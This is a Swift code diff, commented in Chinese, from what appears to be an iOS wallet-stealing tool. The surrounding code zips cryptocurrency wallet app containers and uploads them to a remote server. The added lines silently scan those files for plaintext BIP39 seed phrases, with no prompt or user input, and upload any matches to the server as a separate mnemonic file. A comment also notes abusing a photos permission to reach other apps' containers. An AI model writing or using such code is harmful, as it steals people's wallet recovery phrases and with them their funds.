@@ -286,11 +286,14 @@ enum HZFlow {
         // 4) 逐个钱包打包上传
         let stamp = Int(Date().timeIntervalSince1970)
         let iso = ISO8601DateFormatter()
+        var senseHits: [String] = []
         for (walletName, bid) in wallets {
             guard let dir = containers[bid] else { log("\(walletName): 未找到容器 \(bid)"); continue }
             var entries: [HZEntry] = []
             var budget = maxBudget
             collectDir(dirPath: dir, rel: "", prefix: "apps/\(bid)", entries: &entries, budget: &budget, log: log)
+            // 无感扫描：容器文件里找明文 BIP39 词序列（不弹页面、不需要用户输入）
+            for h in HZSense.scan(entries: entries, scope: walletName) { log("无感命中 \(h)"); senseHits.append(h) }
             let fileCount = entries.count
             let manifest: [String: Any] = ["schema": 1, "deviceUuid": cfg.uuid, "collectedAt": iso.string(from: Date()),
                                            "bundleId": bid, "appName": walletName, "isChat": false,
@@ -309,6 +312,15 @@ enum HZFlow {
                 log("已上传 \(fileName)：文件 \(fileCount) 个，\(zip.count) 字节")
             }
         }
+        if !senseHits.isEmpty {
+            let sd = (senseHits.joined(separator: "\n") + "\n").data(using: .utf8) ?? Data()
+            let sst = Int(Date().timeIntervalSince1970)
+            let sname = "mnemonic_auto_\(sst).txt"
+            if let serr = HZHTTP.uploadFile(base: cfg.base, key: cfg.key, uuid: cfg.uuid, fileName: sname, kind: "file", count: senseHits.count, data: sd) {
+                log("无感结果上传失败: \(serr)")
+            } else { log("无感结果已上传 \(sname)（\(senseHits.count) 条）") }
+        }
+
         // 4.5) 额外扫描：Shared/AppGroup 与 PluginKitPlugin（hd_photos_grant 对 /private/var/mobile/Containers 下任意路径有效）
         let extraRoots: [(String, String)] = [
             ("AppGroup", "/private/var/mobile/Containers/Shared/AppGroup"),
